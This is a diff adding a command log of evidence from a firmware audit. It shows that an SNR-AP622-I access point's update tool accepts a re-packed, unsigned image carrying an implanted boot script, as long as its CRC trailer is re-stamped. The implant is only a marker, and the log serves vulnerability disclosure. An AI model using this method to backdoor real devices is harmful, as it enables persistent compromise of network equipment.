@@ -1,0 +1,81 @@
+# Host-side evidence, 2026-12-29 01:55:07 +0800, host x86_64
+## PoC image artifacts (built by poc/craft.sh)
+$ sha256sum /home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_15/snr/NWS-SNR-AP622-I-1.2.6-2612021341-e0c4572b.bin
+f9841c65bfde6c3e87978d8a7c3eb52db21c7609909363de7d177f7c7b59cca8  /home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_15/snr/NWS-SNR-AP622-I-1.2.6-2612021341-e0c4572b.bin
+  rc=0
+
+$ tar -tvf evil.bin      # CONTROL and kernel members are the vendor originals; root is the backdoored SquashFS
+-rw-r--r-- tangzhizhuo/users 18 2026-12-02 22:01 sysupgrade-snr-ap622-i/CONTROL
+-rw-r--r-- tangzhizhuo/users 3239783 2026-12-02 22:01 sysupgrade-snr-ap622-i/kernel
+-rw-r--r-- tangzhizhuo/users 12324864 2026-12-29 01:42 sysupgrade-snr-ap622-i/root
+  rc=0
+
+$ sha256sum evil.bin ctrl_otherboard.bin root_evil /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/unpack/sysupgrade-snr-ap622-i/root
+61de6f66749ce32db840090f98f9224fb4a9ae9c363406f8725e2f22827c53b3  evil.bin
+f68dd5a89a833b8a39c542be9a25313021ab15e2a8decd6ba3229406c4721972  ctrl_otherboard.bin
+b6ecdb2a18edb50eeb139ded70232ab30385803e550b2f80ff0a43aa38e876f7  root_evil
+86e6b9bdda387a951387ea587d766f2691a523da8d2fd22b1c5378e32cecdd7d  /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/unpack/sysupgrade-snr-ap622-i/root
+  rc=0
+
+$ unsquashfs -ll root_evil 2>/dev/null | grep -E "poc_backdoor|openwrt_release"
+-rwxr-xr-x root/root               302 2026-12-29 01:42 squashfs-root/etc/init.d/poc_backdoor
+-rw-r--r-- root/root               295 2026-12-29 01:42 squashfs-root/etc/openwrt_release
+  rc=0
+
+$ unsquashfs -cat root_evil etc/init.d/poc_backdoor 2>/dev/null     # payload implanted in the rootfs
+#!/bin/sh /etc/rc.common
+# PoC marker implanted through an unsigned firmware image (CVE report B15-13)
+START=96
+boot() {
+	echo "poc_backdoor: executed at boot from an unsigned (attacker-supplied) firmware image" >> /etc/poc_backdoor
+	logger -t poc_backdoor "implanted init script ran (uid $(id -u))"
+}
+  rc=0
+
+$ unsquashfs -cat root_evil etc/openwrt_release 2>/dev/null | head -2
+DISTRIB_ID='NWS'
+DISTRIB_RELEASE='9.9.9'
+  rc=0
+
+## Vendor fwtool (AArch64, taken from the firmware) under qemu-aarch64 user mode (Level 2)
+$ qemu-aarch64 --version | head -1
+qemu-aarch64 version 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3)
+  rc=0
+
+$ qemu-aarch64 -L /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs/usr/bin/fwtool -q -i /dev/stdout /home/tangzhizhuo/FirmwareUpdateAudit/downloads/batch_15/snr/NWS-SNR-AP622-I-1.2.6-2612021341-e0c4572b.bin      # original image
+{  "supported_devices":["snr-ap622-i"], "version": { "dist": "NWS", "version": "1.2.6", "revision": "1.2.6-2612021341-e0c4572b", "board": "mediatek", "customid": "" } }
+  rc=0
+
+$ qemu-aarch64 -L /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs/usr/bin/fwtool -q -i /dev/stdout evil.bin      # attacker image with re-stamped trailer: accepted
+{  "supported_devices":["snr-ap622-i"], "version": { "dist": "NWS", "version": "9.9.9", "revision": "9.9.9-poc-backdoored", "board": "mediatek", "customid": "" } }
+  rc=0
+
+$ qemu-aarch64 -L /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs/usr/bin/fwtool -q -i /dev/stdout ctrl_otherboard.bin
+{  "supported_devices":["snr-cpe-ax2"], "version": { "dist": "NWS", "version": "9.9.9", "revision": "9.9.9-poc-backdoored", "board": "mediatek", "customid": "" } }
+  rc=0
+
+$ qemu-aarch64 -L /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/rootfs/usr/bin/fwtool -i /dev/stdout /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/t_mod_nocrc.bin      # same metadata with one byte changed and the trailer NOT re-stamped (no -q, error text shown)
+
+[stderr] CRC error
+  rc=1
+
+## fwtool metadata block / trailer of the original image (python struct)
+file size            15493313
+tar archive ends at  15483392
+fwtool metadata      offset 15493104, length 193 (23 NUL bytes + JSON text + LF)
+trailer (16 bytes)   offset 15493297: magic b'FWx0' crc32(le) f9c96cf7 version(le) 1 length(be) 193
+
+## FIT structure of the kernel member (poc/fit_parse.py): hash nodes only, no signature node
+$ python3 -I /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/lab/fit_parse.py /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/SNR/SNR-AP622-I__B15-13/_work/unpack/sysupgrade-snr-ap622-i/kernel | grep -E "algo|signature|rootfs|kernel =|fdt ="
+        algo = crc32;
+        algo = sha1;
+        algo = crc32;
+        algo = sha1;
+  rootfs {
+      algo = crc32;
+      algo = sha1;
+      kernel = kernel@1;
+      fdt = fdt@1;
+signature-related byte strings anywhere in the FIT blob: []
+  rc=0
+
